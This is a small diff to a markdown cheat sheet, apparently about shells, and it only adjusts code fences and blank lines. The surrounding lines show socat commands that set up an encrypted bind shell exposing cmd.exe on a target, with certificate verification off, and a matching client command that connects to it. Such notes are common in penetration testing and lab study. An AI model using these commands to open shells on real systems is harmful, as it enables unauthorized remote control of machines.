@@ -147,11 +147,14 @@ cat shell.key shell.crt > shell.pem
 ```
 
 target or provider
+
 ```
 socat OPENSSL-LISTEN:<PORT>,cert=shell.pem,verify=0 EXEC:cmd.exe,pipes
 
+```
 
 client
+
 ```
 socat OPENSSL:<TARGET-IP>:<TARGET-PORT>,verify=0 -
 ```
